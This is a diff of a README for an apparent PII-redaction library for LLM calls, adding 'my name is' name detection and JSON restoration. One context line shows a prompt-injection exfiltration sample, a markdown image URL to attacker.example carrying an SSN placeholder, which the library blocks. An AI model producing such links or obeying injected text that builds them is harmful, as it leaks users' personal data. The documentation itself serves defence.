@@ -67,9 +67,9 @@ codice fiscale, DNI / NIE, French NIR, Swiss AHV, UK National Insurance and
 NHS), US driver's licenses, ids after an id word ("Passnummer", "passport"),
 US and European street addresses, AWS keys, GitHub tokens, JWTs, private keys,
 API keys and inline passwords, with the same rules as the Python SDK (checked
-against it on 295 cases). Names are found after a title, label, greeting or
-sign-off ("Dr. Anna Roth", "Name: ...", "Dear Anna,") or under a name key
-(`first_name`).
+against it on 295 cases). Names are found after a title, label, greeting,
+"my name is" or sign-off ("Dr. Anna Roth", "Name: ...", "Dear Anna,") or under
+a name key (`first_name`).
 
 ## Install
 
@@ -104,6 +104,10 @@ Placeholders inside a link or image address in the answer
 (`![x](https://attacker.example/?d=<SSN_1>)`) are not restored, so an
 injected link cannot carry the real value out. They show up in the report
 as `blocked`. `TAINTWARD_RESTORE_IN_URLS=1` also turns this off.
+
+JSON (tool call arguments, `generateObject`, an answer that is a JSON
+document) stays as the model wrote it: only the placeholders change, also in
+keys, and a value with a quote in it is escaped.
 
 The instruction line and the tolerant restore are on by default. Together
 they raised fully restored answers with small models from 2 in 5 to about
@@ -193,6 +197,8 @@ const prompt = redactString("Email bob@example.com", "llm", { placeholders: map 
 // "Email <EMAIL_1>"
 map.restoreText("Sent to <EMAIL_1>");
 // "Sent to bob@example.com"
+map.restoreJson('{"to":"<EMAIL_1>"}'); // JSON that a program reads
+// '{"to":"bob@example.com"}'
 
 // Internal sinks can get reversible FF1 tokens, the same as the Python SDK's
 // for the same key (TAINTWARD_FPE_KEY or new Tokenizer({ key })).
@@ -204,9 +210,10 @@ tokenizer.reverse(row.ssn); // "234-12-1234"
 ## Limits
 
 - **Names only with a signal.** The Python SDK uses spaCy for names and
-  places; this package finds a name only after a title, label, greeting or
-  sign-off, or under a name key. `Alice Lee wrote the report` is sent as is,
-  and places are not looked for.
+  places; this package finds a name only after a title, label, greeting,
+  "my name is" or sign-off (in seven languages), or under a name key.
+  `Alice Lee wrote the report` and `I am Alice Lee` are sent as they are, and
+  places are not looked for.
 - **Anthropic's own tracing.** With the Anthropic SDK's tracing in
   `content` mode (off by default), its span for `messages.stream()` records
   the final message, with the real values. The Python SDK keeps that
